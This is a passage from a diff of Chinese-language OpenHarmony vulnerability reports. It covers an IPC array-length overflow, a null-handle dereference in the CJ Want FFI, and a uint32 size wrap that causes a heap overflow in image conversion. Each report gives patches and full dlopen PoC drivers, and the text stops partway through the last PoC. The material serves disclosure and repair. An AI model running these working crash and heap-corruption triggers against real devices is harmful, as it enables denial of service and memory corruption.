-把 `value.len + 1` 提升到 `size_t` 计算，使容量预检拒绝巨型 len（补丁 `cases/ipc_cj_write_array_len_overflow/patch.diff`，镜像 `patches/ipc_cj_write_array_len_overflow.patch`）：
+五处容量预检把 uint32 加法提升到 size_t：`CheckWriteCapacity(SIZE * (static_cast<size_t>(value.len) + 1))`（Byte/Short/Int/Boolean/CharArray），或显式拒绝 `value.len == UINT32_MAX` 并在循环前校验；同时保持现有 data 判空（既有修复见 ipc_cj_array_null_validation）。补丁见 cases/ipc_cj_write_array_len_overflow/patch.diff（镜像 patches/ipc_cj_write_array_len_overflow.patch）。
 
-```cpp
-if (CheckWriteCapacity(BYTE_SIZE_32 * (static_cast<size_t>(value.len) + 1))) {
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/communication/ipc/interfaces/innerkits/cj/src/message_sequence_impl.cpp
++++ b/foundation/communication/ipc/interfaces/innerkits/cj/src/message_sequence_impl.cpp
+@@ -369,7 +369,7 @@
+     if (nativeParcel_ == nullptr) {
+         return errorDesc::WRITE_DATA_TO_MESSAGE_SEQUENCE_ERROR;
+     }
+-    if (CheckWriteCapacity(BYTE_SIZE_8 * (value.len + 1))) {
++    if (CheckWriteCapacity(BYTE_SIZE_8 * (static_cast<size_t>(value.len) + 1))) {
+         size_t pos = nativeParcel_->GetWritePosition();
+         nativeParcel_->WriteUint32(value.len);
+         bool result = false;
+@@ -391,7 +391,7 @@
+     if (nativeParcel_ == nullptr) {
+         return errorDesc::WRITE_DATA_TO_MESSAGE_SEQUENCE_ERROR;
+     }
+-    if (CheckWriteCapacity(BYTE_SIZE_32 * (value.len + 1))) {
++    if (CheckWriteCapacity(BYTE_SIZE_32 * (static_cast<size_t>(value.len) + 1))) {
+         size_t pos = nativeParcel_->GetWritePosition();
+         nativeParcel_->WriteUint32(value.len);
+         bool result = false;
+@@ -413,7 +413,7 @@
+     if (nativeParcel_ == nullptr) {
+         return errorDesc::WRITE_DATA_TO_MESSAGE_SEQUENCE_ERROR;
+     }
+-    if (CheckWriteCapacity(BYTE_SIZE_32 * (value.len + 1))) {
++    if (CheckWriteCapacity(BYTE_SIZE_32 * (static_cast<size_t>(value.len) + 1))) {
+         size_t pos = nativeParcel_->GetWritePosition();
+         nativeParcel_->WriteUint32(value.len);
+         bool result = false;
+@@ -501,7 +501,7 @@
+     if (nativeParcel_ == nullptr) {
+         return errorDesc::WRITE_DATA_TO_MESSAGE_SEQUENCE_ERROR;
+     }
+-    if (CheckWriteCapacity(BYTE_SIZE_32 * (value.len + 1))) {
++    if (CheckWriteCapacity(BYTE_SIZE_32 * (static_cast<size_t>(value.len) + 1))) {
+         size_t pos = nativeParcel_->GetWritePosition();
+         nativeParcel_->WriteUint32(value.len);
+         bool result = false;
+@@ -523,7 +523,7 @@
+     if (nativeParcel_ == nullptr) {
+         return errorDesc::WRITE_DATA_TO_MESSAGE_SEQUENCE_ERROR;
+     }
+-    if (CheckWriteCapacity(BYTE_SIZE_32 * (value.len + 1))) {
++    if (CheckWriteCapacity(BYTE_SIZE_32 * (static_cast<size_t>(value.len) + 1))) {
+         size_t pos = nativeParcel_->GetWritePosition();
+         nativeParcel_->WriteUint32(value.len);
+         bool result = false;
+
 ```
-
-对 Byte/Short/Boolean/CharArray 四处做同样修改；必要时在循环前增加 `value.len` 上限校验。
 
 ---
 
@@ -6963,76 +11632,245 @@ if (CheckWriteCapacity(BYTE_SIZE_32 * (static_cast<size_t>(value.len) + 1))) {
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/ability/ability_runtime（CJ Ability FFI 库 libcj_ability_ffi.z.so） |
-| 源码文件 | frameworks/cj/ffi/cj_want_ffi.cpp |
-| 关键行号 | `FFICJWantGetWantInfo` L187-212（L195 cast、L196 `actualWant->GetElement()`）；`FFICJWantGetWantInfoV2` L251-277（L260 同形） |
-| CVE 编号 | （新发现；master 9e413b4d 仍无修复） |
-| CWE 分类 | CWE-476（空指针解引用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | 两个 Want Getter 未判 `want==nullptr` 即 `actualWant->GetElement()`；传 `WantHandle=NULL` 于 cj_want_ffi.cpp:196 SIGSEGV（真库 run_exit=139）；同文件 Delete/AddEntity/ParseUri 均判空，Getter 漏检 |
+| 组件 | foundation/ability/ability_runtime |
+| 源码文件 | foundation/ability/ability_runtime/frameworks/cj/ffi/cj_want_ffi.cpp:187-212（FFICJWantGetWantInfo：L196 actualWant->GetElement() 无判空） |
+| 关键行号 | [187, 277] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-476 |
 
-```cpp
-// cj_want_ffi.cpp（本地修复前形态）
+> 源码片段（`foundation/ability/ability_runtime/frameworks/cj/ffi/cj_want_ffi.cpp:187-212（FFICJWantGetWantInfo：L196 actualWant->GetElement() 无判空）` 关键行号 [187, 277]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    delete actualWant;
+    actualWant = nullptr;
+}
+
 CJWantParams* FFICJWantGetWantInfo(WantHandle want)
 {
     CJWantParams* buffer = static_cast<CJWantParams*>(malloc(sizeof(CJWantParams)));
-    ...
-    auto actualWant = reinterpret_cast<Want*>(want);   // L195
-    auto element = actualWant->GetElement();           // L196 want==nullptr -> SEGV
+    if (buffer == nullptr) {
+        TAG_LOGE(AAFwkTag::DEFAULT, "null buffer");
+        return nullptr;
+    }
+
+    auto actualWant = reinterpret_cast<Want*>(want);
+    auto element = actualWant->GetElement();
+    ElementNameHandle elementName = new ElementName(
+        element.GetDeviceID(), element.GetBundleName(), element.GetAbilityName(), element.GetModuleName());
+    if (elementName == nullptr) {
+        free(buffer);
+        TAG_LOGE(AAFwkTag::DEFAULT, "element name null");
+        return nullptr;
+    }
+    buffer->elementName = elementName;
+    buffer->flags = actualWant->GetFlags();
+    buffer->uri = CreateCStringFromString(actualWant->GetUriString());
+    buffer->action = CreateCStringFromString(actualWant->GetAction());
+    buffer->wantType = CreateCStringFromString(actualWant->GetType());
+    buffer->entities = const_cast<std::vector<std::string>*>(&(actualWant->GetEntities())); // reference vector<String>
+    buffer->parameters = CreateCStringFromString(OHOS::AAFwk::WantParamWrapper(actualWant->GetParams()).ToString());
+    return buffer;
+}
+
+void FFICJWantParamsDelete(CJWantParams* params)
+{
+    if (params == nullptr) {
+
 ```
 
 ### 2. 漏洞详细描述
 
-`FFICJWantGetWantInfo` 分配返回缓冲后直接把 `want` 强转为 `AAFwk::Want*` 并调用 `actualWant->GetElement()`，全程没有 `want == nullptr` 判断；`FFICJWantGetWantInfoV2`（L251-277）在 L260 同形。对比同文件 `FFICJWantDelete`（L178）、`FFICJWantAddEntity`（L234）、`FFICJWantParseUri`（L244）均先判空并返回，说明空句柄是该 FFI 层的预期失败路径，两个 Getter 属漏检。传 `WantHandle=NULL` 即在 L196 解引用空 `Want*`，SIGSEGV 落库内。
+FFICJWantGetWantInfo 先 malloc(buffer) 后执行 `auto actualWant = reinterpret_cast<Want*>(want);`（L195）、`auto element = actualWant->GetElement();`（L196），未检查 want 为 NULL；FFICJWantGetWantInfoV2（L251-277，L260 同行 GetElement）同缺。对照同文件 FFICJWantDelete（L178）、FFICJWantAddEntity（L234）、FFICJWantParseUri（L244）均先判空，说明该 FFI 层约定允许空句柄，Getter 属漏检。上游 master（9e413b4d）仍无修复。
 
-**前置条件（如实说明）**：正常 CJ 运行时 WantHandle 来自 `FFICJWantCreateWithWantInfo`，非空；本条为 FFI 导出边界对句柄参数缺少判空的 CWE-476（与 ability_cj_want_null_element、bundle/udmf 空指针族同类），需直接调用导出符号传 NULL。触发无需服务端，纯本地 dlopen 即可。影响限于调用进程，按 Medium 5.5 计。
+**触发条件**：调用 FFICJWantGetWantInfo(nullptr)。对照：用 FFICJElementNameCreateWithContent("","com.example.test","MainAbility","") 与 FFICJWantCreateWithWantInfo 创建有效 Want，GetWantInfo/GetWantInfoV2 正常返回 uri="ohos://demo" action="act.demo"。
 
-**上游状态**：v5.0/v5.1/v6.0 仅有 V1（L61/L70 同行无判空），v7.0/master 增加 V2（L251/L260 同缺）；2026-12-16 复核 gitcode master 9e413b4d 仍无修复；v4.1 无 cj_want_ffi.cpp，not_affected。
+**影响路径**：FFICJWantGetWantInfo（L187）/ FFICJWantGetWantInfoV2（L251）（CJ_EXPORT，libcj_ability_ffi.z.so 导出）
 
 ### 3. PoC 源代码
 
 ```c
-/* 真库 dlopen 驱动（cases/ability_cj_getwantinfo_null_handle/poc.c） */
-FFICJWantGetWantInfo(NULL);       /* cj_want_ffi.cpp:196 SEGV */
-FFICJWantGetWantInfoV2(NULL);     /* L260 同形 */
+/* Real-library client for ability_runtime CJ Want FFI null handle deref.
+ *
+ * Target: real out/x86_64_virt/ability/ability_runtime/libcj_ability_ffi.z.so
+ * Functions:
+ *   FFICJWantGetWantInfo(WantHandle want)  -> CJWantParams*
+ *   FFICJWantGetWantInfoV2(WantHandle want)-> CJWantParamsV2*
+ *
+ * Neither getter checks `want` before casting it to AAFwk::Want* and calling
+ * actualWant->GetElement().  A null WantHandle dereferences null inside the
+ * library (unlike FFICJWantDelete / FFICJWantAddEntity, which guard null).
+ *
+ *   ./client <lib> control  -> create a real Want, get its info, print fields
+ *   ./client <lib> trigger  -> FFICJWantGetWantInfo(nullptr)
+ */
+#include <dlfcn.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstring>
+
+struct CJWantParams {
+    void *elementName;
+    uint32_t flags;
+    char *uri;
+    char *action;
+    void *entities;
+    char *wantType;
+    char *parameters;
+};
+
+struct CJWantParamsV2 {
+    void *elementName;
+    uint32_t flags;
+    char *uri;
+    char *action;
+    void *entities;
+    char *wantType;
+    char *parameters;
+    void *fdsHead;
+    int64_t fdsSize;
+};
+
+using CreateElementFn = void *(*)(char *, char *, char *, char *);
+using CreateWantFn = void *(*)(CJWantParams);
+using GetInfoFn = CJWantParams *(*)(void *);
+using GetInfoV2Fn = CJWantParamsV2 *(*)(void *);
+using DeleteWantFn = void (*)(void *);
+using DeleteParamsFn = void (*)(CJWantParams *);
+using DeleteParamsV2Fn = void (*)(CJWantParamsV2 *);
+
+int main(int argc, char **argv)
+{
+    if (argc < 3) {
+        fprintf(stderr, "usage: %s <lib> <control|trigger>\n", argv[0]);
+        return 2;
+    }
+    const bool control = (strcmp(argv[2], "control") == 0);
+    void *h = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (h == nullptr) {
+        fprintf(stderr, "[run] dlopen failed: %s\n", dlerror());
+        return 2;
+    }
+    auto createElement = reinterpret_cast<CreateElementFn>(dlsym(h, "FFICJElementNameCreateWithContent"));
+    auto createWant = reinterpret_cast<CreateWantFn>(dlsym(h, "FFICJWantCreateWithWantInfo"));
+    auto getInfo = reinterpret_cast<GetInfoFn>(dlsym(h, "FFICJWantGetWantInfo"));
+    auto getInfoV2 = reinterpret_cast<GetInfoV2Fn>(dlsym(h, "FFICJWantGetWantInfoV2"));
+    auto deleteWant = reinterpret_cast<DeleteWantFn>(dlsym(h, "FFICJWantDelete"));
+    auto deleteParams = reinterpret_cast<DeleteParamsFn>(dlsym(h, "FFICJWantParamsDelete"));
+    auto deleteParamsV2 = reinterpret_cast<DeleteParamsV2Fn>(dlsym(h, "FFICJWantParamsDeleteV2"));
+    if (createElement == nullptr || createWant == nullptr || getInfo == nullptr ||
+        getInfoV2 == nullptr || deleteWant == nullptr || deleteParams == nullptr || deleteParamsV2 == nullptr) {
+        fprintf(stderr, "[run] dlsym failed: %s\n", dlerror());
+        return 2;
+    }
+
+    if (control) {
+        void *element = createElement(const_cast<char *>(""), const_cast<char *>("com.example.test"),
+            const_cast<char *>("MainAbility"), const_cast<char *>(""));
+        if (element == nullptr) {
+            fprintf(stderr, "[run] element creation failed\n");
+            return 3;
+        }
+        CJWantParams p;
+        (void)memset(&p, 0, sizeof(p));
+        p.elementName = element;
+        p.uri = const_cast<char *>("ohos://demo");
+        p.action = const_cast<char *>("act.demo");
+        p.wantType = const_cast<char *>("");
+        p.parameters = const_cast<char *>("{}");
+        void *want = createWant(p);
+        fprintf(stderr, "[run] control created WantHandle=%p\n", want);
+        if (want != nullptr) {
+            CJWantParams *info = getInfo(want);
+            fprintf(stderr, "[run] GetWantInfo returned %p uri=%s action=%s\n",
+                static_cast<void *>(info), info ? info->uri : "(null)", info ? info->action : "(null)");
+            if (info != nullptr) {
+                deleteParams(info);
+            }
+            CJWantParamsV2 *infoV2 = getInfoV2(want);
+            fprintf(stderr, "[run] GetWantInfoV2 returned %p uri=%s action=%s\n",
+                static_cast<void *>(infoV2), infoV2 ? infoV2->uri : "(null)",
+                infoV2 ? infoV2->action : "(null)");
+            if (infoV2 != nullptr) {
+                deleteParamsV2(infoV2);
+            }
+            deleteWant(want);
+        }
+        return 0;
+    }
+
+    fprintf(stderr, "[run] trigger FFICJWantGetWantInfo(nullptr)\n");
+    fflush(stderr);
+    CJWantParams *info = getInfo(nullptr);
+    fprintf(stderr, "[run] returned %p\n", static_cast<void *>(info));
+    fflush(stderr);
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/ability_cj_getwantinfo_null_handle/poc.c`；脚本 `tools/harness/repro/ability_cj_getwantinfo_null_handle/run.sh`。
-
-**运行结果（2026-12-16，真库 libcj_ability_ffi.z.so）**：
-
-```
-trigger: [run] trigger FFICJWantGetWantInfo(nullptr)
-         (SIGSEGV) trigger_exit=139
-         gdb: pc -> libcj_ability_ffi.z.so file offset 0x2829c
-         llvm-addr2line(lib.unstripped)：FFICJWantGetWantInfo.cfi cj_want_ffi.cpp:196
-control: [run] control created WantHandle=0x...
-         [run] GetWantInfo returned 0x... uri=ohos://demo action=act.demo
-         [run] GetWantInfoV2 returned 0x... uri=ohos://demo action=act.demo，control_exit=0
-```
-
-**层级为「真库」**：直接驱动随树产出的 `out/x86_64_virt/ability/ability_runtime/libcj_ability_ffi.z.so`，客户端仅用树内 clang + musl sysroot 编译。证据：`tools/harness/repro/ability_cj_getwantinfo_null_handle/evidence/{trigger,control,gdb_trigger}.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/ability_cj_getwantinfo_null_handle/run.sh      # 真库 trigger SIGSEGV exit 139; control exit 0', 'bash tools/harness/repro/ability_cj_getwantinfo_null_handle/run_gdb.sh  # gdb：libcj_ability_ffi 0x2829c = cj_want_ffi.cpp:196']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/ability/ability_runtime` 的 `libcj_ability_ffi.z.so`（CJ Want FFI）。
-- **影响功能**：`FFICJWantGetWantInfo` / `FFICJWantGetWantInfoV2`。
-- **影响版本**：v5.0（537c7c59）、v5.1（ece6c4ad）、v6.0（67996fa5）仅 V1 受影响；v7.0（af53a61a）、master（9e413b4d）V1+V2 均受影响；v4.1 无文件 → not_affected。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.5）。确定的空指针解引用（真库 SIGSEGV），影响限于调用进程。
+**影响的代码模块**：foundation/ability/ability_runtime
+
+**影响的功能模块**：foundation/ability/ability_runtime · frameworks/cj/ffi
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 9e413b4d2f52 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 5 = 运行实证 1 + 符号探测 4；not_affected 1；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-两入口首行判空 want（补丁 `cases/ability_cj_getwantinfo_null_handle/patch.diff`，镜像 `patches/ability_cj_getwantinfo_null_handle.patch`）：
+在 FFICJWantGetWantInfo / FFICJWantGetWantInfoV2 入口增加 `if (want == nullptr) { TAG_LOGE(AAFwkTag::DEFAULT, "null want"); return nullptr; }`（补丁见 cases/ability_cj_getwantinfo_null_handle/patch.diff，镜像 patches/ability_cj_getwantinfo_null_handle.patch）。
 
-```cpp
-if (want == nullptr) {
-    TAG_LOGE(AAFwkTag::DEFAULT, "null want");
-    return nullptr;
-}
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/ability/ability_runtime/frameworks/cj/ffi/cj_want_ffi.cpp
++++ b/foundation/ability/ability_runtime/frameworks/cj/ffi/cj_want_ffi.cpp
+@@ -186,6 +186,10 @@
+ 
+ CJWantParams* FFICJWantGetWantInfo(WantHandle want)
+ {
++    if (want == nullptr) {
++        TAG_LOGE(AAFwkTag::DEFAULT, "null want");
++        return nullptr;
++    }
+     CJWantParams* buffer = static_cast<CJWantParams*>(malloc(sizeof(CJWantParams)));
+     if (buffer == nullptr) {
+         TAG_LOGE(AAFwkTag::DEFAULT, "null buffer");
+@@ -250,6 +254,10 @@
+ 
+ CJWantParamsV2* FFICJWantGetWantInfoV2(WantHandle want)
+ {
++    if (want == nullptr) {
++        TAG_LOGE(AAFwkTag::DEFAULT, "null want");
++        return nullptr;
++    }
+     CJWantParamsV2* buffer = static_cast<CJWantParamsV2*>(malloc(sizeof(CJWantParamsV2)));
+     if (buffer == nullptr) {
+         TAG_LOGE(AAFwkTag::DEFAULT, "null buffer");
+
 ```
 
 ---
-
 
 ## image-rgba1010102-budget-wrap
 
@@ -7040,74 +11878,291 @@ if (want == nullptr) {
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/multimedia/image_framework（libimage_native.z.so） |
-| 源码文件 | frameworks/innerkitsimpl/converter/src/image_format_convert_utils.cpp |
-| 关键行号 | `YUVToRGBA1010102SoftDecode` L586-607（L589 `static_cast<size_t>(yDInfo.yWidth * yDInfo.yHeight * BYTES_PER_PIXEL_RGB)`）；同形 L235 / L479 / L517 |
-| CVE 编号 | （新发现；master 08b939bc 已修复） |
-| CWE 分类 | CWE-190（整数溢出/回绕）→ CWE-787（堆越界写） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:H/PR:L/UI:N/S:U/C:N/I:L/A:H` = 5.3） |
-| 评级依据 | 宽度×高度×3 在 uint32 内回绕为 1，new uint8_t[1] 后 swscale 按 45761×62571 写 RGB24，在 yuv2rgb_write_full 目的写处 SIGSEGV（真库 run_exit=139）；触发需极端几何参数，定 Medium 5.3 |
+| 组件 | foundation/multimedia/image_framework |
+| 源码文件 | foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert_utils.cpp:586-607（YUVToRGBA1010102SoftDecode：L589 uint32 乘法回绕） |
+| 关键行号 | [589, 601] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-190, CWE-787 |
 
-```cpp
-// image_format_convert_utils.cpp（本地修复前形态，YUVToRGBA1010102SoftDecode）
-size_t midBufferSize = static_cast<size_t>(yDInfo.yWidth * yDInfo.yHeight * BYTES_PER_PIXEL_RGB); // L589
-if (midBufferSize == 0 || midBufferSize > PIXEL_MAP_MAX_RAM_SIZE) return false;
-uint8_t *midBuffer = new(std::nothrow) uint8_t[midBufferSize]();
-...
-if (!SoftDecode(srcParam, midParam)) ... // swscale NV12->RGB888 输出到 midBuffer
+> 源码片段（`foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert_utils.cpp:586-607（YUVToRGBA1010102SoftDecode：L589 uint32 乘法回绕）` 关键行号 [589, 601]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    }
+    return true;
+}
+
+static bool YUVToRGBA1010102SoftDecode(const YUVDataInfo &yDInfo, SrcConvertParam &srcParam,
+                                       DestConvertParam &destParam)
+{
+    size_t midBufferSize = static_cast<size_t>(yDInfo.yWidth * yDInfo.yHeight * BYTES_PER_PIXEL_RGB);
+    if (midBufferSize == 0 || midBufferSize > PIXEL_MAP_MAX_RAM_SIZE) {
+        IMAGE_LOGE("Invalid destination buffer size is 0!");
+        return false;
+    }
+    uint8_t *midBuffer = nullptr;
+    midBuffer = new(std::nothrow) uint8_t[midBufferSize]();
+    if (midBuffer == nullptr) {
+        IMAGE_LOGE("Apply space for dest buffer failed!");
+        return false;
+    }
+    DestConvertParam midParam = {yDInfo.yWidth, yDInfo.yHeight};
+    midParam.format = PixelFormat::RGB_888;
+    midParam.buffer = midBuffer;
+    midParam.slice[0] = midParam.buffer;
+    midParam.stride[0] = static_cast<int>(yDInfo.yWidth * BYTES_PER_PIXEL_RGB);
+    if (!SoftDecode(srcParam, midParam)) {
+        IMAGE_LOGE("RGB manual conversion to YUV failed!");
+        delete[] midBuffer;
+        return false;
+    }
+    RGBDataInfo rgbInfo;
+    rgbInfo.width = yDInfo.yWidth;
+
 ```
 
 ### 2. 漏洞详细描述
 
-`ImageFormatConvertUtils::NV12ToRGBA1010102` / `NV21ToRGBA1010102` 经 `YUVToRGB10` 进入 `YUVToRGBA1010102SoftDecode`，中间缓冲大小在 L589 用 `yDInfo.yWidth * yDInfo.yHeight * 3` 计算：三个操作数均为 uint32，先乘后 `static_cast<size_t>`。取 `w=45761、h=62571` 时 `45761*62571*3 = 8,589,934,593 = 2*2^32+1`，回绕为 1，`new uint8_t[1]` 通过 `==0 || >600MB` 检查；随后 `SoftDecode`（swscale NV12→RGB888）按 45761×62571 输出，在 `libswscale/output.c:1948` `yuv2rgb_write_full` 的 `dest[0] = R >> 22;` 写入 1 字节分配之外的堆内存，SIGSEGV。同文件 L235 `P010ToRGBA10101012SoftDecode`、L479 `RGB10ToYuv`、L517 `RGBA1010102ToP010SoftDecode` 采用同一 uint32 乘法模式（未在本次 PoC 逐一触发）。
+YUVToRGBA1010102SoftDecode 的 L589 计算 `size_t midBufferSize = static_cast<size_t>(yDInfo.yWidth * yDInfo.yHeight * BYTES_PER_PIXEL_RGB);`：括号内乘法为 uint32×uint32×uint32，w=45761,h=62571 时 45761*62571*3=8,589,934,593=2*2^32+1 回绕为 1，new uint8_t[1] 通过；随后 SoftDecode（swscale NV12→RGB888）按 45761×62571 输出，在 output.c:1948 yuv2rgb_write_full 的 `dest[0] = R >> 22` 越界写堆。同文件 L235 P010ToRGBA10101012SoftDecode、L479/L517 RGB10ToYuv/RGBA1010102ToP010SoftDecode 采用同一 uint32 乘法模式（未在本次 PoC 逐一触发）。master 08b939bc 已以 ImageUtils::CheckMulOverflow<uint32_t> + size_t 首操作数修复，本树与 5.0-7.0 未修。
 
-**前置条件（如实说明）**：调用方直接调用导出符号并给出极端 `YUVDataInfo` 宽度/高度（正常解码路径需极大图像元数据组合），AC:H；影响为堆破坏/进程崩溃，按 Medium 5.3 计（与 image_framework_p010_budget_wrap 同口径）。
+**触发条件**：调用 NV12ToRGBA1010102(src=6GiB MAP_NORESERVE 匿名源缓冲, YUVDataInfo{yWidth=45761,yHeight=62571,uvWidth=22881,uvHeight=31286,yStride=45761,uvStride=45762,yOffset=0,uvOffset=45761*62571}, DestConvertInfo{width=45761,height=62571,format=RGBA_1010102,buffer=64B}, SRGB)。对照：w=8,h=8→midBufferSize=192，返回 true。
 
-**上游状态**：v5.0/v5.1/v6.0/v7.0 同文件均保留 `(yWidth * yHeight * bpp)` uint32 乘法且无 `CheckMulOverflow`；master 08b939bc 在 L624 增加 `ImageUtils::CheckMulOverflow<uint32_t>(yWidth, yHeight, BYTES_PER_PIXEL_RGB)` 并将乘法改为 `static_cast<size_t>(yWidth) * yHeight * bpp`，全文件 8 处 CheckMulOverflow，已修复（fixed）。
+**影响路径**：ImageFormatConvertUtils::NV12ToRGBA1010102 / NV21ToRGBA1010102 → YUVToRGB10 → YUVToRGBA1010102SoftDecode（L586-607）
 
 ### 3. PoC 源代码
 
 ```c
-/* 真库 dlopen 驱动（cases/image_rgba1010102_budget_wrap/poc.c） */
-uint8_t *src = mmap(NULL, need, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANONYMOUS|MAP_NORESERVE, -1, 0);
-YUVDataInfo yuv = { .yWidth=45761, .yHeight=62571, .uvWidth=22881, .uvHeight=31286,
-                    .yStride=45761, .uvStride=45762, .uvOffset=45761u*62571u };
-DestConvertInfo dest = { .width=45761, .height=62571, .format=RGBA_1010102, .buffer=dst64 };
-NV12ToRGBA1010102(src, yuv, dest, SRGB);  /* midBufferSize=1; swscale 目的写 SIGSEGV */
+/* Real-library client for image_framework RGBA1010102 conversion budget wrap.
+ *
+ * Target: real libimage_native.z.so
+ *   OHOS::Media::ImageFormatConvertUtils::NV12ToRGBA1010102(
+ *       const uint8_t* src, const YUVDataInfo& yDInfo, DestConvertInfo& destInfo, ColorSpace)
+ *   symbol _ZN4OHOS5Media23ImageFormatConvertUtils17NV12ToRGBA1010102EPKhRKNS0_11YUVDataInfoERNS0_15DestConvertInfoENS0_10ColorSpaceE
+ *
+ * YUVToRGBA1010102SoftDecode computes
+ *   size_t midBufferSize = (size_t)(yDInfo.yWidth * yDInfo.yHeight * 3);
+ * with uint32_t arithmetic before the cast.  For w=45761, h=62571 the product
+ * wraps to 1 (3*w*h mod 2^32 = 1), so new uint8_t[1] is allocated and then
+ * SoftDecode (swscale NV12->RGB888) writes the full width*height*3 bytes.
+ *
+ *   ./client <lib> control  -> 8x8 NV12 -> RGBA1010102, returns true
+ *   ./client <lib> trigger  -> w*h*3 wraps to 1 byte, heap overflow write
+ */
+#include <dlfcn.h>
+#include <sys/mman.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstring>
+#include <vector>
+
+struct Size {
+    int32_t width;
+    int32_t height;
+};
+
+struct YUVDataInfo {
+    Size imageSize;
+    uint32_t yWidth;
+    uint32_t yHeight;
+    uint32_t uvWidth;
+    uint32_t uvHeight;
+    uint32_t yStride;
+    uint32_t uStride;
+    uint32_t vStride;
+    uint32_t uvStride;
+    uint32_t yOffset;
+    uint32_t uOffset;
+    uint32_t vOffset;
+    uint32_t uvOffset;
+};
+
+struct YUVConvertColorSpaceDetails {
+    uint8_t srcRange;
+    uint8_t dstRange;
+    int32_t srcYuvConversion;
+    int32_t dstYuvConversion;
+};
+
+struct DestConvertInfo {
+    uint32_t width;
+    uint32_t height;
+    int32_t format;
+    int32_t allocType;
+    uint8_t* buffer;
+    uint32_t bufferSize;
+    uint32_t yStride;
+    uint32_t uvStride;
+    uint32_t yOffset;
+    uint32_t uvOffset;
+    void* context;
+    YUVConvertColorSpaceDetails yuvConvertCSDetails;
+};
+
+using ConvertFn = bool (*)(const uint8_t*, const YUVDataInfo&, DestConvertInfo&, int32_t);
+
+static const char* kSym =
+    "_ZN4OHOS5Media23ImageFormatConvertUtils17NV12ToRGBA1010102EPKhRKNS0_11YUVDataInfoERNS0_15DestConvertInfoENS0_10ColorSpaceE";
+
+int main(int argc, char **argv)
+{
+    if (argc < 3) {
+        fprintf(stderr, "usage: %s <lib> <control|trigger>\n", argv[0]);
+        return 2;
+    }
+    const bool control = (strcmp(argv[2], "control") == 0);
+    void *h = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (h == nullptr) {
+        fprintf(stderr, "[run] dlopen failed: %s\n", dlerror());
+        return 2;
+    }
+    auto fn = reinterpret_cast<ConvertFn>(dlsym(h, kSym));
+    if (fn == nullptr) {
+        fprintf(stderr, "[run] dlsym failed: %s\n", dlerror());
+        return 2;
+    }
+
+    uint32_t w = control ? 8u : 45761u;
+    uint32_t hgt = control ? 8u : 62571u;
+    YUVDataInfo yuv = {};
+    yuv.imageSize = { static_cast<int32_t>(w), static_cast<int32_t>(hgt) };
+    yuv.yWidth = w;
+    yuv.yHeight = hgt;
+    yuv.uvWidth = (w + 1) / 2;
+    yuv.uvHeight = (hgt + 1) / 2;
+    yuv.yStride = w;
+    yuv.uvStride = yuv.uvWidth * 2;
+    yuv.yOffset = 0;
+    yuv.uvOffset = w * hgt;
+    std::vector<uint8_t> srcControl;
+    std::vector<uint8_t> dst(control ? (w * hgt * 4) : 64, 0x00);
+    uint8_t *srcPtr = nullptr;
+    size_t srcMapSize = 0;
+    if (control) {
+        srcControl.assign((w * hgt * 3) / 2, 0x40);
+        srcPtr = srcControl.data();
+    } else {
+        /* Give swscale a genuinely mapped (lazy zero-page) NV12 source so the
+         * first fault observed is the 1-byte midBuffer destination overflow,
+         * not an out-of-bounds read of the caller's source buffer. */
+        size_t need = static_cast<size_t>(yuv.uvOffset) +
+            static_cast<size_t>(yuv.uvStride) * static_cast<size_t>(yuv.uvHeight) + 4096;
+        srcMapSize = need;
+        void *m = mmap(nullptr, srcMapSize, PROT_READ | PROT_WRITE,
+            MAP_PRIVATE | MAP_ANONYMOUS | MAP_NORESERVE, -1, 0);
+        if (m == MAP_FAILED) {
+            perror("mmap src");
+            return 2;
+        }
+        srcPtr = static_cast<uint8_t*>(m);
+    }
+    DestConvertInfo dest = {};
+    dest.width = w;
+    dest.height = hgt;
+    dest.format = 10; /* PixelFormat::RGBA_1010102 */
+    dest.allocType = 0;
+    dest.buffer = dst.data();
+    dest.bufferSize = static_cast<uint32_t>(dst.size());
+    fprintf(stderr, "[run] %s NV12ToRGBA1010102 w=%u h=%u src=%p dst=%p (midBufferSize=(uint32)(w*h*3)=%u)\n",
+        control ? "control" : "trigger", w, hgt, static_cast<void*>(srcPtr),
